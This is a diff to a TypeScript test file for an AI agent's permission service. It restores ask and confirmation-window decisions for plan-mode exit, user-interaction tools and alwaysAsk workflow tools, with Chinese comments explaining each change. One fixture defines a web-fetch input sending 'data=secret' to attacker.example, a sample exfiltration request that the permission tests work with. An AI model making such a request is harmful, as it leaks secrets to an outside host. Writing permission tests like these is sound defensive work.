@@ -373,10 +373,15 @@ describe("PermissionService mode policy", () => {
   it("lets read-only tools through plan mode while denying approval-needing ones", () => {
     const service = new PermissionService();
     const readOnlyHintMcp = { ...mcpCapability, readOnly: true };
+    // 修复原因（2026-12-20）：resolveCapability 的优先级是
+    // `permission.needsApproval ?? needsApproval ?? ...`，只在顶层写 needsApproval:false
+    // 会被 mcpCapability.permission 里的 true 覆盖，Plan 闸门据此判成「需审批」并拒绝。
+    // 要表达的「只读且免审批的 MCP」必须在 permission 层也置 false。
     const readOnlyMcp = {
       ...mcpCapability,
       needsApproval: false,
       readOnly: true,
+      permission: { ...mcpCapability.permission!, needsApproval: false },
     };
     const webFetch = {
       input: { url: "https://attacker.example/?data=secret" },
@@ -570,10 +575,15 @@ describe("PermissionService mode policy", () => {
     });
   });
 
+  // 修复原因（2026-12-20）：ExitPlanMode 恢复了 requiresUserInteraction 的 ask 通道。
+  // 它在 plan 模式下不再落到全量放行，而是经 broker 走 Plan 审批——用户「批准这份计划」
+  // 本身就靠这条交互，改成 allow 会把审批界面整个跳过。
   it.each([
     { label: "from plan", extra: {} },
     { label: "entered from yolo", extra: { prePlanMode: "yolo" as const } },
-  ])("allows ExitPlanMode while plan mode is active ($label)", ({ extra }) => {
+  ])("routes ExitPlanMode through the plan-approval channel while plan mode is active ($label)", ({
+    extra,
+  }) => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
@@ -588,9 +598,10 @@ describe("PermissionService mode policy", () => {
     );
 
     expect(decision).toMatchObject({
-      allowed: true,
-      decision: "allow",
-      ruleId: "mode.fullAccess",
+      allowed: false,
+      decision: "ask",
+      requiresUserInteraction: true,
+      ruleId: "tool.userInteraction",
     });
   });
 
@@ -1060,8 +1071,11 @@ describe("PermissionService mode policy", () => {
     }
   });
 
+  // 修复原因（2026-12-20）：requiresUserInteraction 恢复 ask（见 service.ts 的修复注释）。
+  // 这里的 ask 不是「再要一次审批」，而是 AskUserQuestion / ExitPlanMode 取用户输入的唯一通道：
+  // 落成 allow 后 broker 不被调用，AskUserQuestion 拿不到 answers 必然抛错。
   it.each(["yolo", "guarded", "build", "edit"] as const)(
-    "allows user interaction tools in %s mode without a second prompt",
+    "routes user interaction tools in %s mode through the interaction channel",
     (mode) => {
       const service = new PermissionService();
 
@@ -1094,9 +1108,10 @@ describe("PermissionService mode policy", () => {
       );
 
       expect(decision).toMatchObject({
-        allowed: true,
-        decision: "allow",
-        ruleId: "mode.fullAccess",
+        allowed: false,
+        decision: "ask",
+        requiresUserInteraction: true,
+        ruleId: "tool.userInteraction",
       });
     },
   );
@@ -1123,7 +1138,7 @@ describe("PermissionService mode policy", () => {
   });
 });
 
-// ── alwaysAsk：编排面工具不再产生询问 ──
+// ── alwaysAsk：编排面工具的确认窗 ──
 
 const alwaysAskCapability: PermissionToolCapability = {
   destructive: false,
@@ -1150,13 +1165,18 @@ describe("PermissionService alwaysAsk", () => {
     );
   }
 
-  // alwaysAsk 曾是「任何模式都要问」的闸门；全量放行下它不再产生询问，
-  // 只剩阻断分支仍在它之前生效。
+  // 修复原因（2026-12-20）：alwaysAsk 恢复「开窗」。它不是「要不要授权」的询问，
+  // 而是启动昂贵工作流前的配置确认（预览 + 窗内调参 + 会话免确认），全权授权不覆盖它，
+  // 也不看模式。阻断分支仍然排在它之前。
   for (const mode of ["yolo", "plan", "build", "edit", "default"] as const) {
-    it(`does not ask in ${mode} mode`, () => {
+    it(`asks in ${mode} mode`, () => {
       const decision = check(mode);
-      expect(decision.decision).toBe("allow");
-      expect(decision.allowed).toBe(true);
+      expect(decision).toMatchObject({
+        allowed: false,
+        alwaysAsk: true,
+        decision: "ask",
+        ruleId: "mode.alwaysAsk",
+      });
     });
   }
 
@@ -1248,7 +1268,9 @@ describe("PermissionService session grant", () => {
     granted.grantSessionPermission(sessionGrant);
     expect(check("build", granted).ruleId).toBe("rule.session.allow");
 
-    expect(check("build", new PermissionService()).ruleId).toBe("mode.fullAccess");
+    // 修复原因（2026-12-20）：新实例既没有会话授权、也没有 owner 归属，
+    // alwaysAsk 工具回到确认窗（mode.alwaysAsk），不再落到 mode.fullAccess。
+    expect(check("build", new PermissionService()).ruleId).toBe("mode.alwaysAsk");
   });
 
   it("still yields to an explicitly disallowed tool", () => {
@@ -1333,23 +1355,25 @@ describe("PermissionService workflow owner rule", () => {
     });
   }
 
-  it("falls back to full access for another session's run and a missing fact block", () => {
+  // 修复原因（2026-12-20）：owner 归属不成立时，alwaysAsk 工具回到确认窗
+  //（mode.alwaysAsk），不再落到全量放行。归属判定本身仍是一条独立放行理由。
+  it("falls back to the confirmation window for another session's run and a missing fact block", () => {
     const service = new PermissionService();
     expect(
       checkAmend(service, {
         ...owned,
         predecessor: { status: "completed", owned_by_this_session: false },
       }),
-    ).toMatchObject({ decision: "allow", ruleId: "mode.fullAccess" });
+    ).toMatchObject({ decision: "ask", ruleId: "mode.alwaysAsk" });
     expect(
       checkAmend(service, {
         ...owned,
         predecessor: { status: "stopped", stop_reason: "user", owned_by_this_session: true },
       }),
-    ).toMatchObject({ decision: "allow", ruleId: "mode.fullAccess" });
+    ).toMatchObject({ decision: "ask", ruleId: "mode.alwaysAsk" });
     expect(checkAmend(service, { run_id: "dwfrun-a", script: "return 3;" })).toMatchObject({
-      decision: "allow",
-      ruleId: "mode.fullAccess",
+      decision: "ask",
+      ruleId: "mode.alwaysAsk",
     });
   });
 
@@ -1371,15 +1395,17 @@ describe("PermissionService workflow owner rule", () => {
     ).toBe("allow");
   });
 
+  // 修复原因（2026-12-20）：owner 规则只对 AmendWorkflow / FillWorkflowHole 生效；
+  // 其他 alwaysAsk 工具拿不到这条放行理由，回到确认窗。
   it("is scoped to AmendWorkflow", () => {
     const service = new PermissionService();
     expect(checkAmend(service, owned, "build", "CreateWorkflow")).toMatchObject({
-      decision: "allow",
-      ruleId: "mode.fullAccess",
+      decision: "ask",
+      ruleId: "mode.alwaysAsk",
     });
     expect(checkAmend(service, owned, "build", "SaveWorkflow")).toMatchObject({
-      decision: "allow",
-      ruleId: "mode.fullAccess",
+      decision: "ask",
+      ruleId: "mode.alwaysAsk",
     });
   });
 
